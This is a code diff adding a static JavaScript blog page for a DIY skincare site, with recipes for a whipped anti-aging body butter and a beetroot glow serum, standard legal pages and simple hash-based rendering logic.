+  <h3 style="margin-bottom:12px;font-size:24px;line-height:1.4;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Tags</h3>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Organ Detox</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Clean Eating</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Whole Foods</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Liver Health</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Gut Health</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Natural Cleanse</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Healthy Diet</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Nutrition Tips</span>
+</div>`
+            },
+            {
+                id: 'diy-anti-aging-body-butter-firm-skin',
+                title: 'DIY Anti-Aging Body Butter for Firm Skin',
+                date: 'May 5, 2026',
+                image: './assets/DIY Anti-Aging Body Butter for Firm Skin.jpg',
+                excerpt: `Whip up your own luxurious anti-aging body butter with just a handful of natural ingredients! 🧴 Shea and cocoa butter lock in moisture while rosehip and jojoba oils fight fine lines and boost firmness. It's rich, fluffy, and smells like a spa day.
+• Whip until light and fluffy for that dreamy texture
+• Store in a cool, dark place to keep it fresh longer
+Perfect for dry, mature or sensitive skin. Save this recipe and treat your skin tonight! ✨`,
+                content: `<p>There is something deeply satisfying about scooping your own homemade body butter out of a jar you whipped up yourself. This anti-aging version is built around a handful of natural, skin loving ingredients that firm, nourish, and lock in moisture far better than most store-bought lotions, without the long ingredient list you cannot pronounce. Best of all, it comes together in six simple steps and yields a rich, cloud-like texture that feels like a spa treatment every single night.</p>
+
+<p>Whether your skin is dry, mature, sensitive or simply craving more hydration, this whipped body butter recipe is worth adding to your self-care rotation.</p>
+
+<div style="background:#f8fafc;border:1px solid #dbe4ee;border-radius:12px;padding:18px 20px;margin:24px 0;">
+  <h3 style="margin-top:0;margin-bottom:12px;font-size:24px;line-height:1.4;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Key Takeaways</h3>
+  <ul style="margin:0;padding-left:20px;">
+    <li>This 100g batch uses three simple phases: butters, liquid oils and actives</li>
+    <li>Shea and cocoa butter form a rich, protective base that locks in moisture</li>
+    <li>Rosehip and jojoba oil bring antioxidants and lightweight nourishment</li>
+    <li>Vitamin E oil helps fight free radicals and extends the shelf life of your butter</li>
+    <li>Whipping the mixture is what creates that signature light, fluffy texture</li>
+    <li>Suitable for dry, mature, sensitive and normal skin types alike</li>
+  </ul>
+</div>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">Why Whipped Body Butter Works So Well for Aging Skin</h2>
+<p>As skin matures, it naturally loses some of its ability to retain moisture and produce collagen, which can lead to a loss of firmness and elasticity. Whipped body butters solve this by combining occlusive butters, which seal moisture in, with nourishing oils that deliver antioxidants and fatty acids directly to the skin barrier. Unlike heavy balms, whipping air into the mixture creates a lighter texture that absorbs beautifully without feeling greasy.</p>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">Ingredients Breakdown (100g Batch)</h2>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Phase A: Butters</h3>
+<ul>
+  <li>40g Shea Butter</li>
+  <li>20g Cocoa Butter</li>
+</ul>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Phase B: Liquid Oils</h3>
+<ul>
+  <li>15g Sweet Almond Oil</li>
+  <li>10g Rosehip Oil</li>
+  <li>10g Jojoba Oil</li>
+</ul>
+
+<h3 style="font-size:24px;line-height:1.4;margin:28px 0 14px;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Phase C: Actives</h3>
+<ul>
+  <li>3g Vitamin E Oil</li>
+  <li>1g Essential Oil, optional</li>
+</ul>
+
+<h4 style="font-size:20px;line-height:1.4;margin:22px 0 12px;color:#334155;font-weight:700;background:#f8fafc;padding:10px 14px;border-radius:8px;">Why These Ingredients Work Together</h4>
+<p>Shea and cocoa butter are rich in fatty acids that mimic the skin's own lipids, forming a protective barrier that prevents water loss. Sweet almond oil adds lightweight hydration, rosehip oil is prized for its vitamin A and antioxidant content, and jojoba oil closely resembles the skin's natural sebum, which helps it absorb without clogging pores.</p>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">Step by Step: How To Make It</h2>
+<ol>
+  <li>Melt the shea and cocoa butter together in a double boiler until fully liquid</li>
+  <li>Remove from heat, let cool slightly, then stir in the almond, rosehip and jojoba oils</li>
+  <li>Chill the mixture in the refrigerator for 15 to 20 minutes until it firms up slightly</li>
+  <li>Whip with a hand mixer until the mixture turns light, pale and fluffy</li>
+  <li>Fold in the vitamin E oil and your optional essential oil</li>
+  <li>Transfer to a clean, airtight jar for storage</li>
+</ol>
+
+<p style="background:#f8fafc;border-left:4px solid #2563eb;padding:16px 18px;border-radius:10px;margin:22px 0;color:#1e293b;"><strong>Important:</strong> Avoid overheating the butters during the melting stage. High heat can degrade some of the beneficial compounds in shea butter and any oils you add later.</p>
+
+<div style="background:#f0f9ff;border:1px solid #bae6fd;border-radius:12px;padding:18px 20px;margin:24px 0;">
+  <h3 style="margin-top:0;margin-bottom:12px;font-size:24px;line-height:1.4;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Expert Insight</h3>
+  <p style="margin:0;">Jojoba oil is technically a liquid wax, not a true oil, which is part of why it mimics human sebum so closely. This makes it an excellent choice for improving firmness and elasticity without leaving skin feeling heavy or oily.</p>
+</div>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">Use and Care</h2>
+<ul>
+  <li>Apply to slightly damp skin for the best absorption</li>
+  <li>Use at night when your skin has more time to soak in the nourishment</li>
+  <li>Store the jar in a cool, dark place to protect the oils from breaking down</li>
+</ul>
+
+<p style="background:#fff7ed;border:1px solid #fed7aa;padding:16px 18px;border-radius:10px;margin:22px 0;color:#9a3412;"><strong>Pro Tip:</strong> If you are adding an essential oil for scent, always patch test it on your inner arm first, especially if you have sensitive or reactive skin.</p>
+
+<div style="background:#f8fafc;border:1px solid #dbe4ee;border-radius:12px;padding:18px 20px;margin:24px 0;">
+  <h3 style="margin-top:0;margin-bottom:12px;font-size:24px;line-height:1.4;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">At a Glance</h3>
+  <ul style="margin:0;padding-left:20px;">
+    <li>Six simple steps from melting to jarring</li>
+    <li>100 percent natural, chemical free ingredients</li>
+    <li>Locks in moisture and improves firmness and elasticity over time</li>
+    <li>Great for dry, mature, sensitive and normal skin types</li>
+  </ul>
+</div>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">Final Thoughts</h2>
+<p>This whipped body butter proves that effective anti-aging skincare does not need a long ingredient list or a dermatology budget. With a handful of pantry-friendly butters and oils, you get a rich, protective, genuinely luxurious product made exactly the way you want it. Make a batch this weekend and let your skin do the rest.</p>
+
+<div style="margin-top:28px;">
+  <h3 style="margin-bottom:12px;font-size:24px;line-height:1.4;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Tags</h3>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">DIY Body Butter</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Anti-Aging Skincare</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Shea Butter</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Natural Beauty</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Homemade Skincare</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Firming Cream</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Clean Beauty</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Whipped Butter Recipe</span>
+</div>`
+            },
+            {
+                id: 'diy-beetroot-glow-serum',
+                title: 'DIY Beetroot Glow Serum',
+                date: 'June 18, 2026',
+                image: './assets/DIY Beetroot Glow Serum.jpg',
+                excerpt: `Get that natural, lit-from-within glow with this 4-ingredient Beetroot Glow Serum! 🌹 Beetroot juice brightens, rose water soothes, and aloe vera plus vitamin E lock in hydration for smoother, healthier looking skin.
+• Apply 3-4 drops at night and massage until absorbed
+• Store in the fridge and use within 7-10 days for freshness
+Simple, fresh and totally natural. Save this recipe for your next glow-up night! 💕`,
+                content: `<p>If your skin has been looking a little dull lately, this beetroot glow serum might just become your new favorite nighttime ritual. Beetroot is loaded with antioxidants, vitamins and minerals that help brighten skin, reduce the look of blemishes and bring back a natural, healthy glow. Combined with just three other simple ingredients, this DIY serum comes together in minutes and stores easily in your fridge for whenever you need a glow boost.</p>
+
+<p>No complicated steps, no long ingredient list, just fresh, effective skincare made in your own kitchen.</p>
+
+<div style="background:#f8fafc;border:1px solid #dbe4ee;border-radius:12px;padding:18px 20px;margin:24px 0;">
+  <h3 style="margin-top:0;margin-bottom:12px;font-size:24px;line-height:1.4;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Key Takeaways</h3>
+  <ul style="margin:0;padding-left:20px;">
+    <li>Only 4 ingredients needed: beetroot juice, rose water, aloe vera gel and vitamin E oil</li>
+    <li>Beetroot is rich in antioxidants that help brighten and even out skin tone</li>
+    <li>Rose water soothes while aloe vera locks in hydration</li>
+    <li>The full recipe takes just four quick steps to mix together</li>
+    <li>Store in the fridge and use within 7 to 10 days for the freshest results</li>
+    <li>Apply at night for the best absorption and a glow that shows by morning</li>
+  </ul>
+</div>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">Why Beetroot Deserves a Spot in Your Skincare Routine</h2>
+<p>Beetroot is packed with betalains, powerful antioxidant pigments that give it that deep red color and are also linked to reducing oxidative stress on skin cells. It is also rich in vitamin C, which supports collagen production and helps fade the look of dark spots over time. Combined with its natural anti-inflammatory properties, beetroot is quickly becoming a favorite in the world of clean, DIY skincare.</p>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">What You Will Need</h2>
+<ul>
+  <li>2 tbsp fresh beetroot juice</li>
+  <li>1 tbsp rose water</li>
+  <li>1 tbsp aloe vera gel</li>
+  <li>2 to 3 drops vitamin E oil</li>
+</ul>
+
+<h4 style="font-size:20px;line-height:1.4;margin:22px 0 12px;color:#334155;font-weight:700;background:#f8fafc;padding:10px 14px;border-radius:8px;">What Each Ingredient Brings</h4>
+<p>Beetroot juice brightens and evens out tone, rose water calms and gently tones the skin, aloe vera gel delivers deep hydration and soothes irritation, and vitamin E oil helps protect skin cells from environmental stress while extending the life of your serum.</p>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">How To Make Your Beetroot Glow Serum</h2>
+<ol>
+  <li>Extract fresh beetroot juice by blending and straining a small piece of beetroot</li>
+  <li>Add the rose water and mix well</li>
+  <li>Add the aloe vera gel and mix nicely until fully combined</li>
+  <li>Add the vitamin E oil and stir again</li>
+  <li>Pour the finished serum into a clean glass bottle</li>
+</ol>
+
+<p style="background:#f8fafc;border-left:4px solid #2563eb;padding:16px 18px;border-radius:10px;margin:22px 0;color:#1e293b;"><strong>Important:</strong> Beetroot juice can temporarily stain skin and fabric, so apply carefully and rinse hands well after mixing. Always patch test on your inner arm before your first full application.</p>
+
+<div style="background:#f0f9ff;border:1px solid #bae6fd;border-radius:12px;padding:18px 20px;margin:24px 0;">
+  <h3 style="margin-top:0;margin-bottom:12px;font-size:24px;line-height:1.4;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Quick Note</h3>
+  <p style="margin:0;">Because this serum contains fresh beetroot juice with no preservatives, consistency is what makes it work. Using it nightly, rather than occasionally, is what leads to a noticeably brighter complexion over time.</p>
+</div>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">How To Use It</h2>
+<p>Apply 3 to 4 drops onto a clean face at night, then gently massage in circular motions until fully absorbed. Follow up with your regular moisturizer to seal everything in.</p>
+
+<p style="background:#fff7ed;border:1px solid #fed7aa;padding:16px 18px;border-radius:10px;margin:22px 0;color:#9a3412;"><strong>Pro Tip:</strong> Use the freshest beetroot you can find for the best antioxidant content, and always store the finished serum in the refrigerator to keep it effective for the full 7 to 10 days.</p>
+
+<div style="background:#f8fafc;border:1px solid #dbe4ee;border-radius:12px;padding:18px 20px;margin:24px 0;">
+  <h3 style="margin-top:0;margin-bottom:12px;font-size:24px;line-height:1.4;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">At a Glance</h3>
+  <ul style="margin:0;padding-left:20px;">
+    <li>4 natural ingredients, 4 quick steps</li>
+    <li>Brightens, improves texture and reduces the look of spots</li>
+    <li>Apply nightly for a natural, healthy glow</li>
+    <li>Keep refrigerated and use within 7 to 10 days</li>
+  </ul>
+</div>
+
+<h2 style="font-size:30px;line-height:1.3;margin:36px 0 18px;color:#0f172a;border-bottom:2px solid #e2e8f0;padding-bottom:10px;font-weight:700;">Final Thoughts</h2>
+<p>Glowing skin does not always require a ten step routine or expensive serums. Sometimes it is a beetroot from the fridge and three other simple ingredients away. Give this recipe a try, stick with it for a couple of weeks, and watch your natural glow come through.</p>
+
+<div style="margin-top:28px;">
+  <h3 style="margin-bottom:12px;font-size:24px;line-height:1.4;color:#1e293b;font-weight:700;padding-left:12px;border-left:4px solid #cbd5e1;">Tags</h3>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Beetroot Serum</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">DIY Skincare</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Natural Glow</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Homemade Beauty</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Antioxidant Skincare</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Clean Beauty Recipe</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Glowing Skin Tips</span>
+  <span style="display:inline-block;background:#eef2f7;color:#1f2937;padding:6px 10px;border-radius:999px;margin:4px 6px 0 0;font-size:13px;">Rose Water Benefits</span>
+</div>`
+            }
+        ];
+
+        // Static Legal Pages (Required for AdSense & Pinterest)
+        const pages = {
+            'about': {
+                title: 'About Us',
+                content: `
+                    <p>Welcome to <strong>DIY Glowing Skin</strong>!</p>
+                    <p>Our mission is to create a positive, inspiring, and safe space on the internet where we share natural beauty rituals, DIY skincare recipes, and wellness tips you can actually use.</p>
+                    <p>Whether you are here to whip up your own body butter, try a new face serum, or simply learn what foods love your body from the inside out, we are glad you stopped by. We strive to provide high-quality, family-friendly content that keeps skincare simple and natural.</p>
+                    <p>Thank you for being part of our community!</p>
+                `
+            },
+            'privacy': {
+                title: 'Privacy Policy',
+                content: `
+                    <p><strong>Last updated: May 2026</strong></p>
+                    <p>At DIY Glowing Skin, one of our main priorities is the privacy of our visitors. This Privacy Policy document contains types of information that is collected and recorded by us and how we use it.</p>
+
+                    <h3>Log Files</h3>
+                    <p>We follow a standard procedure of using log files. The information collected includes internet protocol (IP) addresses, browser type, Internet Service Provider (ISP), date and time stamp, referring/exit pages, and possibly the number of clicks. These are not linked to any information that is personally identifiable. The purpose of the information is for analyzing trends and administering the site.</p>
+
+                    <h3>Cookies and Web Beacons</h3>
+                    <p>Like any other website, we use "cookies". These cookies are used to store information including visitors' preferences, and the pages on the website that the visitor accessed or visited. The information is used to optimize the users' experience by customizing our web page content based on visitors' browser type and/or other information.</p>
+
+                    <h3>Google AdSense & Third-Party Privacy Policies</h3>
+                    <p>Third-party ad servers or ad networks use technologies like cookies, JavaScript, or Web Beacons that are used in their respective advertisements and links that appear on our blog. They automatically receive your IP address when this occurs.</p>
+                    <ul>
+                        <li>Third-party vendors, including Google, use cookies to serve ads based on a user's prior visits to your website or other websites.</li>
+                        <li>Google's use of advertising cookies enables it and its partners to serve ads to your users based on their visit to your sites and/or other sites on the Internet.</li>
+                        <li>Users may opt out of personalized advertising by visiting Google's <a href="https://www.google.com/settings/ads" target="_blank" rel="noopener noreferrer">Ads Settings</a>. Alternatively, you can opt out of a third-party vendor's use of cookies for personalized advertising by visiting <a href="https://www.aboutads.info/choices/" target="_blank" rel="noopener noreferrer">www.aboutads.info</a>.</li>
+                    </ul>
+
+                    <h3>Pinterest and Social Media</h3>
+                    <p>We may use social media features, such as the Pinterest "Save" button or Pinterest analytics tags, which may collect your IP address and which page you are visiting on our site, and may set a cookie to enable the feature to function properly. Your interactions with these features are governed by the privacy policy of the company providing it (e.g., the <a href="https://policy.pinterest.com/en/privacy-policy" target="_blank" rel="noopener noreferrer">Pinterest Privacy Policy</a>).</p>
+
+                    <h3>Children's Information</h3>
+                    <p>Another part of our priority is adding protection for children while using the internet. We encourage parents and guardians to observe, participate in, and/or monitor and guide their online activity. We do not knowingly collect any Personal Identifiable Information from children under the age of 13. If you think that your child provided this kind of information on our website, we strongly encourage you to contact us immediately and we will do our best efforts to promptly remove such information from our records.</p>
+                `
+            },
+            'terms': {
+                title: 'Terms of Service',
+                content: `
+                    <p><strong>Effective Date: May 2026</strong></p>
+                    <h3>1. Acceptance of Terms</h3>
+                    <p>By accessing and using this website, you accept and agree to be bound by the terms and provision of this agreement.</p>
+
+                    <h3>2. User Conduct</h3>
+                    <p>Our blog is a family-friendly space. You agree to use the site only for lawful purposes. You agree not to take any action that might compromise the security of the site, render the site inaccessible to others, or otherwise cause damage to the site or the content.</p>
+
+                    <h3>3. Intellectual Property</h3>
+                    <p>The content, organization, graphics, design, and other matters related to the Site are protected under applicable copyrights and proprietary rights. The copying or redistribution by you of any such matters is strictly prohibited without our express written permission.</p>
+
+                    <h3>4. Disclaimer of Warranties</h3>
+                    <p>The materials on our website are provided on an 'as is' basis. We make no warranties, expressed or implied, regarding the accuracy, likely results, or reliability of the use of the materials on its website. Recipes and wellness tips shared here are for informational purposes only and are not a substitute for professional medical advice.</p>
+
+                    <h3>5. Links to Other Websites</h3>
+                    <p>Our website may contain links to third-party web sites or services (such as advertisers or social media platforms like Pinterest) that are not owned or controlled by us. We have no control over, and assume no responsibility for, the content or privacy policies of any third party web sites.</p>
+                `
+            },
+            'contact': {
+                title: 'Contact Us',
+                content: `
+                    <p>We would love to hear from you! Whether you have a question about our content, need assistance with our website, or want to inquire about our Privacy Policy and Terms of Service, feel free to reach out.</p>
+                    <p><strong>Email:</strong> <a href="mailto:contact@carolynadamsulo-creator.github.io">contact@carolynadamsulo-creator.github.io</a></p>
+                    <p>Please note that we aim to respond to all inquiries within 48 to 72 hours. We kindly ask that all communications remain respectful and appropriate.</p>
+                `
+            }
+        };
+
+        // 2. Application Logic
+        const app = document.getElementById('app');
+        const blogUsername = "DIY Glowing Skin";
+        const avatarUrl = "./assets/blog-avatar.jpg"; // A placeholder avatar
+
+        // Function to render the home page (list of posts)
+        function renderHome() {
+            let html = '';
+            posts.forEach(post => {
+                html += `
+                    <div class="post-card" onclick="navigate('post', '${post.id}')">
+                        <div class="post-header">
+                            <img class="avatar" src="${avatarUrl}" alt="Avatar">
+                            <span class="username">${blogUsername}</span>
+                        </div>
+                        <img class="post-image" src="${post.image}" alt="${post.title}" onerror="this.onerror=null; this.src='https://via.placeholder.com/540x400?text=Image+Not+Found'">
+                        <div class="post-content">
+                            <h2>${post.title}</h2>
+                            <p>${post.excerpt}</p>
+                        </div>
+                        <div class="post-footer">
+                            <span>${post.date}</span>
+                            <span style="letter-spacing: 10px; font-size: 1.1rem;">↻ ♥</span>
+                        </div>
+                    </div>
+                `;
+            });
+            app.innerHTML = html;
+        }
+
+        // Function to render a static page (like Privacy Policy)
+        function renderPage(pageId) {
+            const page = pages[pageId];
+
+            if (!page) {
+                app.innerHTML = `<p style="color: white;">Page not found.</p><a class="back-button" onclick="navigate('home')">&larr; Back to Dashboard</a>`;
+                return;
+            }
+
+            app.innerHTML = `
+                <a class="back-button" onclick="navigate('home')">&larr; Back to Dashboard</a>
+                <div class="single-post">
+                    <div class="post-content" style="padding-top: 30px; padding-bottom: 30px;">
+                        <h1>${page.title}</h1>
+                        ${page.content}
+                    </div>
+                </div>
+            `;
+            window.scrollTo(0, 0); // Scroll to top
+        }
+
+        // Function to render a single post
+        function renderPost(postId) {
+            const post = posts.find(p => p.id === postId);
+
+            if (!post) {
+                app.innerHTML = `<p style="color: white;">Post not found.</p><a class="back-button" onclick="navigate('home')">&larr; Back to Dashboard</a>`;
+                return;
+            }
+
+            app.innerHTML = `
+                <a class="back-button" onclick="navigate('home')">&larr; Back to Dashboard</a>
+                <div class="single-post">
+                    <div class="post-header">
+                        <img class="avatar" src="${avatarUrl}" alt="Avatar">
+                        <span class="username">${blogUsername}</span>
+                    </div>
+                    <img class="post-image" src="${post.image}" alt="${post.title}" onerror="this.onerror=null; this.src='https://via.placeholder.com/540x400?text=Image+Not+Found'">
+                    <div class="post-content">
+                        <h1>${post.title}</h1>
+                        ${post.content}
+                    </div>
+                    <div class="post-footer">
+                        <span>${post.date}</span>
+                        <span style="letter-spacing: 10px; font-size: 1.1rem;">↻ ♥</span>
+                    </div>
+                </div>
+            `;
+            window.scrollTo(0, 0); // Scroll to top
+        }
+
+        // Simple router/navigator
+        function navigate(view, id = null) {
+            if (view === 'home') {
+                window.location.hash = '';
+                renderHome();
+            } else if (view === 'post') {
+                window.location.hash = id;
+                renderPost(id);
+            } else if (view === 'page') {
+                window.location.hash = id;
+                renderPage(id);
+            }
+        }
+
+        // Listen for browser back/forward buttons
+        window.addEventListener('hashchange', () => {
+            const hash = window.location.hash.replace('#', '');
+            if (hash) {
+                // Check if the hash matches a static page, otherwise assume it's a post
+                if (pages[hash]) {
+                    renderPage(hash);
+                } else {
+                    renderPost(hash);
+                }
+            } else {
+                renderHome();
+            }
+        });
+
+        // Initial Load
+        const initialHash = window.location.hash.replace('#', '');
+        if (initialHash) {
+            if (pages[initialHash]) {
+                renderPage(initialHash);
+            } else {
+                renderPost(initialHash);
+            }
+        } else {
+            renderHome();
+        }
+    </script>
+</body>
+
+</html>
